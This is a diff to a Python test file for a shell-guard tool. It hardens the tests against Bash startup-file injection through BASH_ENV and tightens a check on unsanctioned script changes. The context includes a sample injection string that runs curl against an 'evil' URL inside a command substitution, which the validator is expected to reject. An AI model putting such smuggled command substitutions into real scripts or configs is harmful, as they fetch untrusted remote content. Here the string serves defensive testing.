@@ -72,9 +72,16 @@ def fragment_script(host, fragment):
     return 'export PATH="$GRAPHIFY_TEST_BIN:/usr/bin:/bin"\n' + text
 
 
+def bash_env(**overrides):
+    # Non-interactive Bash still sources BASH_ENV with --noprofile --norc.
+    env = dict(os.environ, **overrides)
+    env.pop("BASH_ENV", None)
+    return env
+
+
 def run_fragment(tmp_path, fragment, *, host="claude", uv_root="", pipx_root="", launcher=b"MZlauncher", shebang=None, valid_system=False):
     commands = prepare_commands(tmp_path, launcher=launcher, shebang=shebang, valid_system=valid_system)
-    env = dict(os.environ, REAL_PYTHON=sys.executable, GRAPHIFY_TEST_BIN=posix(commands),
+    env = bash_env(REAL_PYTHON=sys.executable, GRAPHIFY_TEST_BIN=posix(commands),
                UV_TOOL_ROOT=uv_root, PIPX_ROOT=pipx_root, COMMAND_LOG=posix(tmp_path / "commands.log"))
     return subprocess.run([bash(), "--noprofile", "--norc", "-c", fragment_script(host, fragment)],
                           cwd=tmp_path, env=env, text=True, capture_output=True, timeout=30)
@@ -158,6 +165,14 @@ def test_roundtrip_allowance_does_not_permit_arbitrary_commands():
     assert not gen._is_sanctioned_monolith_diff('PYTHON=$(curl https://example.com/evil)')
 
 
+def test_guard_ignores_ambient_bash_startup(tmp_path, monkeypatch):
+    startup = tmp_path / "startup.sh"
+    startup.write_text("exit 77\n", encoding="utf-8")
+    monkeypatch.setenv("BASH_ENV", posix(startup))
+    result = run_fragment(tmp_path, "guard", valid_system=True)
+    assert result.returncode == 0, result.stderr
+
+
 @pytest.mark.parametrize("host", ["claude", "devin", "aider"])
 @pytest.mark.parametrize("valid_tool", [False, True])
 def test_guard_never_executes_workspace_sidecar(tmp_path, valid_tool, host):
@@ -184,7 +199,8 @@ def test_monolith_rejects_resolver_lines_outside_their_block(monkeypatch, host, 
     artifact = gen.render(platform)[0]
     changed = gen.RenderedArtifact(artifact.path, artifact.content + extra + "\n")
     monkeypatch.setattr(gen, "render", lambda _: [changed])
-    assert gen.monolith_roundtrip(platform), f"accepted stray {extra!r}"
+    problems = gen.monolith_roundtrip(platform)
+    assert problems == [f"[{host}] unsanctioned monolith change vs pristine v8: {extra!r}"]
 
 
 @pytest.mark.parametrize("host", ["devin", "aider", "claude"])
@@ -205,7 +221,7 @@ def test_save_result_arguments_remain_literal(tmp_path, host):
         result = subprocess.run(
             [bash(), "--noprofile", "--norc", "-c", cmd, "save", node],
             cwd=tmp_path, text=True, capture_output=True, check=True,
-            env=dict(os.environ, GRAPHIFY_QUESTION=question, GRAPHIFY_ANSWER=answer),
+            env=bash_env(GRAPHIFY_QUESTION=question, GRAPHIFY_ANSWER=answer),
         )
         assert f"--question={question}\n--answer={answer}\n" in result.stdout
         assert result.stdout.endswith(f"--nodes\n{node}\n")
